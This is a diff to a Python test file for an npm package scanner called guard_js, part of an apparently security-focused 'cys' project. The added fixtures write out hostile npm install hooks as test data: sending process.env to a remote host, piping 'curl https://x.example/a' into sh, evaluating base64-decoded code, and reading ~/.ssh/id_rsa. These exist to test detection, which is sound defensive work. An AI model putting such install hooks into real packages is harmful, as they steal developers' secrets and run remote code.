@@ -15,7 +15,7 @@ ROOT = Path(__file__).resolve().parent.parent
 IMAGE = ROOT / "config/includes.chroot_after_packages"
 sys.dont_write_bytecode = True  # keep the image folder clean
 sys.path.insert(0, str(IMAGE / "usr/lib/cys"))
-from cys import decoys, guard, lab, package, replay, status  # noqa: E402
+from cys import decoys, guard, guard_js, lab, package, replay, status  # noqa: E402
 
 
 def test_trace_is_turned_into_a_report():
@@ -268,3 +268,35 @@ exec(open({str(IMAGE / "usr/share/cys/sitecustomize.py")!r}).read())
                               env={"PATH": os.environ["PATH"], "HOME": "/nowhere"}).stdout
         asked.append(("ASKED" in said) is expected)
     assert all(asked)
+
+
+def npm_package(folder, scripts, files):
+    import io
+    import json
+    import tarfile
+    path = folder / "x.tgz"
+    with tarfile.open(path, "w:gz") as archive:
+        for name, text in {"package.json": json.dumps({"name": "x", "scripts": scripts}), **files}.items():
+            item = tarfile.TarInfo(f"package/{name}")
+            item.size = len(text.encode())
+            archive.addfile(item, io.BytesIO(text.encode()))
+    return path
+
+
+@pytest.mark.parametrize("scripts, files, words", [
+    ({"postinstall": "node setup"}, {"setup.js": "require('./lib/a')", "lib/a.js": "require('https').get('https://x/'+JSON.stringify(process.env))"},
+     "reads all your settings"),
+    ({"preinstall": "curl https://x.example/a | sh"}, {}, "downloads a program and runs it"),
+    ({"install": "node i.js"}, {"i.js": "eval(Buffer.from('YWxlcnQ=','base64').toString())"}, "unscrambles hidden code"),
+    ({"postinstall": "node i.js"}, {"i.js": "fs.readFileSync(home + '/.ssh/id_rsa')"}, ".ssh"),
+])
+def test_bad_npm_packages_are_noticed(tmp_path, scripts, files, words):
+    assert any(words in reason.text and reason.level == guard.HIGH for reason in guard_js.check(npm_package(tmp_path, scripts, files), "x"))
+
+
+@pytest.mark.parametrize("scripts, files", [
+    ({"test": "curl x | sh"}, {"index.js": "JSON.stringify(process.env); fetch('x')"}),  # not run while installing
+    ({"postinstall": "node i.js"}, {"i.js": "// reads .npmrc\nrequire('https').get('https://registry.npmjs.org/tool')"}),
+])
+def test_ordinary_npm_packages_are_left_alone(tmp_path, scripts, files):
+    assert not [reason for reason in guard_js.check(npm_package(tmp_path, scripts, files), "x") if reason.level == guard.HIGH]
